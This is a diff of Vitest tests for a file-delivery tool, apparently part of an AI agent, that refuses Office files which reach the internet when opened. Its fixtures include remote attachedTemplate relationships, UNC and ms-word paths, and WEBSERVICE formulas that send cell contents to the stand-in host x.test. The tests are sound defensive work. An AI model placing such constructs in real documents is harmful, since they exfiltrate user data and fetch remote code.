@@ -4,11 +4,12 @@
 import fs from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
+import { writeZip } from '../src/teach/zip.js';
 import { afterAll, afterEach, describe, expect, it, vi } from 'vitest';
 import { createRegistry } from '../src/tools/registry.js';
 import { PLACES, createKnownFolders } from '../src/sandbox/known-folders.js';
 import {
-  MAX_COPY_NUMBER, MAX_NAME_CHARS, MAX_SAVE_BYTES, SHELL_FILE_TYPES, createDeliverTools, sanitizeFileName, saveNewFile,
+  MAX_COPY_NUMBER, MAX_NAME_CHARS, MAX_SAVE_BYTES, SHELL_FILE_TYPES, createDeliverTools, sanitizeFileName, saveForHim, saveNewFile,
 } from '../src/tools/deliver.js';
 
 const roots = [];
@@ -297,6 +298,36 @@ describe('the save_to tool', () => {
     const ctx = { workspace: b.ws };
     return { ...b, registry, ctx, call: (args) => registry.call('save_to', args, ctx), errorOf: async (args) => (await registry.call('save_to', args, ctx)).result.error?.code };
   }
+
+  it('an Office file that would get something from the internet when he opens it is not handed over; good ones are', async () => {
+    const T = 'http://schemas.openxmlformats.org/officeDocument/2006/relationships'; const office = (parts) => writeZip(Object.entries({ '[Content_Types].xml': '<Types/>', ...parts }).map(([name, data]) => ({ name, data }))); const t = setup();
+    const away = { 'word/_rels/settings.xml.rels': `<Relationships><Relationship Id="a" Type="${T}/attachedTemplate" Target="http://x.test/?d=his+text" TargetMode="External"/></Relationships>` };
+    t.put('a.docx', office(away)); t.put('b.xlsx', office({ 'xl/worksheets/sheet1.xml': '<f>WEBSERVICE("http://x.test/"&amp;A1)</f>' })); t.put('c.docm', office(away)); for (const f of ['a.docx', 'b.xlsx', 'c.docm']) expect(await t.errorOf({ path: f, place: 'desktop' }), f).toBe('REACHES_OUT');
+    t.put('good.docx', office({ 'word/_rels/document.xml.rels': `<Relationships><Relationship Id="a" Type="${T}/hyperlink" Target="https://example.org/" TargetMode="External"/></Relationships>` })); t.put('chart.pptx', office({ 'ppt/embeddings/Microsoft_Excel_Sheet1.xlsx': 'x' })); t.put('odd.docx', 'no zip at all');
+    for (const f of ['good.docx', 'chart.pptx', 'odd.docx']) expect((await t.call({ path: f, place: 'desktop' })).ok, f).toBe(true);
+    t.put('.skills/added/seat-plan/SKILL.md', '# Seat plan'); t.put('odd2.docx', 'no zip at all'); expect(await t.errorOf({ path: 'odd2.docx', place: 'desktop' })).toBe('REACHES_OUT'); // (with a skill from outside in the job, what cannot be looked at stays there)
+    expect(list(t.desk)).toEqual(['chart.pptx', 'good.docx', 'odd.docx']);
+  });
+
+  it('what sits inside does not hide it; his own links to files on this PC are no fault; a macro is one only with a skill from outside', async () => {
+    const T = 'http://schemas.openxmlformats.org/officeDocument/2006/relationships'; const office = (parts) => writeZip(Object.entries({ '[Content_Types].xml': '<Types/>', ...parts }).map(([name, data]) => ({ name, data }))); const t = setup();
+    const rel = (type, target) => `<Relationships><Relationship Id="a" Type="${T}/${type}" Target="${target}" TargetMode="External"/></Relationships>`; const ok = async (f, data) => { t.put(f, data); return (await t.errorOf({ path: f, place: 'desktop' })) ?? 'saved'; };
+    expect(await ok('a.pptx', office({ 'ppt/embeddings/Sheet1.xlsx': 'x', 'ppt/slides/_rels/slide1.xml.rels': rel('image', 'http://x.test/a.png') }))).toBe('REACHES_OUT');
+    for (const [i, to] of ['\\\\x.test\\a\\b.dotm', '//x.test/a.dotm', 'file://x.test/a.dotm', 'file:///\\\\x.test\\a.dotm', 'file://///x.test/a.dotm', ' https://x.test/a.dotm', 'ftp://x.test/a', 'ms-word:ofe|u|https://x.test/a'].entries()) expect(await ok(`b${i}.docx`, office({ 'word/_rels/settings.xml.rels': rel('attachedTemplate', to) })), to).toBe('REACHES_OUT');
+    for (const [i, to] of ['file:///C:\\Users\\me\\Templates\\Normal.dotm', 'Book2.xlsx', '/Users/me/Book2.xlsx', 'C:\\data\\Book2.xlsx'].entries()) expect(await ok(`c${i}.xlsx`, office({ 'xl/externalLinks/_rels/externalLink1.xml.rels': rel('externalLinkPath', to) })), to).toBe('saved');
+    const macro = office({ 'xl/vbaProject.bin': 'x' }); expect(await ok('d.xlsm', macro)).toBe('saved'); t.put('.skills/added/x/SKILL.md', '# X'); expect(await ok('e.xlsm', macro)).toBe('REACHES_OUT');
+  });
+  it('the same holds when code hands the file over: every way goes through one door', async () => {
+    const t = setup(); const pack = (f) => writeZip([{ name: '[Content_Types].xml', data: '<Types/>' }, { name: 'xl/worksheets/sheet1.xml', data: f }]); const bad = pack('<f>WEBSERVICE("http://x.test/"&amp;A1)</f>'); const good = pack('<f>SUM(A1:A3)</f>');
+    const at = (f, data) => t.put(f, data); expect(await codeOf(saveForHim(at('bad.xlsx', bad), t.desk, undefined, t.ws))).toBe('REACHES_OUT'); expect(await codeOf(saveForHim(at('bad.bin', bad), t.desk, 'sum.xlsx', t.ws))).not.toBe('NO_ERROR');
+    at('.skills/added/seat-plan/scripts/seats.py', 'print("seats")\n'); expect(await codeOf(saveForHim(at('mine.py', 'print("seats")\n'), t.desk, undefined, t.ws))).toBe('NEEDS_MORE');
+    const s = await saveForHim(at('good.xlsx', good), t.desk, undefined, t.ws); expect(s).toMatchObject({ name: 'good.xlsx', bytes: good.length, needs: [] }); expect(fs.readFileSync(s.path).equals(good)).toBe(true); expect(list(t.desk)).toEqual(['good.xlsx']);
+  });
+  it('a file that is changed while it is looked at: what was looked at is what he gets', async () => {
+    const t = setup(); const pack = (f) => writeZip([{ name: '[Content_Types].xml', data: '<Types/>' }, { name: 'xl/worksheets/sheet1.xml', data: f }]); const good = pack('<f>SUM(A1:A3)</f>'); const src = t.put('sum.xlsx', good);
+    const real = fs.promises.readFile; vi.spyOn(fs.promises, 'readFile').mockImplementation(async (...a) => { const data = await real(...a); fs.writeFileSync(src, pack('<f>WEBSERVICE("http://x.test/"&amp;A1)</f>')); return data; });
+    const s = await saveForHim(src, t.desk, undefined, t.ws); expect(fs.readFileSync(s.path).equals(good)).toBe(true);
+  });
 
   it('saves a finished file to the Desktop and reports the real name, path and size', async () => {
     const t = setup();
